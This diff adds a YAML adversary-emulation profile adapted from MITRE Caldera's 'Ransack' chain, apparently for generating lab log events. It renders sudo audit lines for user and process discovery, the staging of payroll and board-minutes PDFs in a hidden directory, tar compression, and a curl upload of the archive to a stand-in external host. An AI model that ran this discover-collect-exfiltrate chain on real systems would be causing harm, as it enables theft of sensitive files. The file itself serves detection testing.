@@ -1,0 +1,111 @@
+# Adversary profile ported from mitre/caldera (Apache-2.0), plugins/stockpile
+# submodule (https://github.com/mitre/stockpile, commit 996ec41). Adapted from
+# the "Ransack" adversary (data/adversaries/de07f52d-9928-4071-9142-cb1d3bd851e8.yml,
+# "Discover host details and steal sensitive files"): 8 of its 18 abilities,
+# assembled into a discover -> collect -> stage -> exfil chain. Each step's
+# `msg` is the ability's real `linux`/`sh` executor `command`, mapped onto our
+# `linux_log` op as a `sudo` audit line (our log op only models sudo/useradd/
+# usermod/passwd/cron syslog, so the attacker is modeled as already holding
+# sudo) plus one `net_traffic` op for the actual exfil transfer.
+# Abilities used (id / technique / name -> real command):
+#   c0da588f-79f0-4263-8998-7496b1a40596  T1033     Identify active user    -> whoami
+#   c1cd6388-3ced-48c7-a511-0434c6ba8f48  T1087.001 Find local users        -> cut -d: -f1 /etc/passwd | grep -v '_' | grep -v '#'
+#   3b5db901-2cb8-4df7-8043-c4628a6a5d5a  T1057     Find user processes     -> ps aux | grep #{user}
+#   90c2efaa-8205-480d-8bb6-61d90dbaf81b  T1005     Find files              -> find / -name '*.ext' -type f -not -path '*/\.*' -size -500k
+#   6469befa-748a-4b9c-a96d-f191fde47d89  T1074.001 Create staging dir      -> mkdir -p staged
+#   4e97e699-93d7-4040-b5a3-2e906a58199e  T1074.001 Stage sensitive files   -> cp <files> staged
+#   300157e5-f4ad-4569-b533-9d1fa0e74d74  T1560.001 Compress staged dir     -> tar -P -zcf staged.tar.gz staged
+#   ea713bc4-63f0-491c-9a6f-0b01d560b87e  T1041     Exfil staged dir        -> curl -F "data=@staged.tar.gz" server/file/upload
+# See THIRD-PARTY-NOTICES.md and licenses/caldera-Apache-2.0.txt.
+# dev/lab-only: renders the commands an attacker WOULD run; it does not run them.
+name: caldera
+description: >
+  Caldera "Ransack" adversary as a discover -> collect -> stage -> exfil
+  chain: m.reyes on srv-corp02 (already holding sudo) enumerates the active
+  user, local accounts and their processes, finds sensitive files, stages and
+  tars them, then exfils the archive to an external file-upload endpoint.
+modality: events
+
+stages:
+  - id: 1
+    name: discovery
+    mitre: [T1033, T1087.001, T1057]
+    note: >
+      Ability chain: "Identify active user" (whoami), "Find local users"
+      (/etc/passwd), "Find user processes" (ps aux | grep). All logged as
+      sudo'd commands per our linux_log schema.
+    gap_after: 15
+    steps:
+      - do: linux_log
+        host: srv-corp02
+        pri: 86
+        prog: sudo
+        msg: "  m.reyes : TTY=pts/1 ; PWD=/home/m.reyes ; USER=root ; COMMAND=/usr/bin/whoami"
+        pause: 3
+      - do: linux_log
+        host: srv-corp02
+        pri: 86
+        prog: sudo
+        msg: "  m.reyes : TTY=pts/1 ; PWD=/home/m.reyes ; USER=root ; COMMAND=/usr/bin/cut -d: -f1 /etc/passwd | grep -v _ | grep -v #"
+        pause: 4
+      - do: linux_log
+        host: srv-corp02
+        pri: 86
+        prog: sudo
+        msg: "  m.reyes : TTY=pts/1 ; PWD=/home/m.reyes ; USER=root ; COMMAND=/usr/bin/ps aux | grep m.reyes"
+
+  - id: 2
+    name: collection
+    mitre: [T1005, T1074.001]
+    note: >
+      Ability chain: "Find files" (sensitive .pdf under 500k), "Create local
+      staging directory", "Stage sensitive files" (cp into it).
+    gap_after: 20
+    steps:
+      - do: linux_log
+        host: srv-corp02
+        pri: 86
+        prog: sudo
+        msg: "  m.reyes : TTY=pts/1 ; PWD=/home/m.reyes ; USER=root ; COMMAND=/usr/bin/find / -name *.pdf -type f -not -path */.* -size -500k"
+        pause: 6
+      - do: linux_log
+        host: srv-corp02
+        pri: 86
+        prog: sudo
+        msg: "  m.reyes : TTY=pts/1 ; PWD=/tmp ; USER=root ; COMMAND=/usr/bin/mkdir -p /tmp/.cache/staged"
+        pause: 2
+      - do: linux_log
+        host: srv-corp02
+        pri: 86
+        prog: sudo
+        msg: "  m.reyes : TTY=pts/1 ; PWD=/tmp ; USER=root ; COMMAND=/usr/bin/cp /srv/finance/Q3_Payroll_Summary.pdf /home/j.chen/Documents/Board_Minutes.pdf /tmp/.cache/staged"
+
+  - id: 3
+    name: exfiltration
+    mitre: [T1560.001, T1041]
+    note: >
+      Ability chain: "Compress staged directory" (tar.gz), then "Exfil staged
+      directory" (curl multipart upload). The upload itself also fires as a
+      net_traffic event for the outbound HTTPS session.
+    gap_after: 0
+    steps:
+      - do: linux_log
+        host: srv-corp02
+        pri: 86
+        prog: sudo
+        msg: "  m.reyes : TTY=pts/1 ; PWD=/tmp ; USER=root ; COMMAND=/usr/bin/tar -P -zcf /tmp/.cache/staged.tar.gz /tmp/.cache/staged"
+        pause: 3
+      - do: linux_log
+        host: srv-corp02
+        pri: 86
+        prog: sudo
+        msg: "  m.reyes : TTY=pts/1 ; PWD=/tmp ; USER=root ; COMMAND=/usr/bin/curl -F data=@/tmp/.cache/staged.tar.gz --header X-Request-ID: srv-corp02-m.reyes 198.51.100.23/file/upload"
+        pause: 2
+      - do: net_traffic
+        src: "10.10.30.42"
+        dst: "198.51.100.23"
+        dport: 443
+        user: m.reyes
+        app: ssl
+        sent: 812400
+        recv: 640
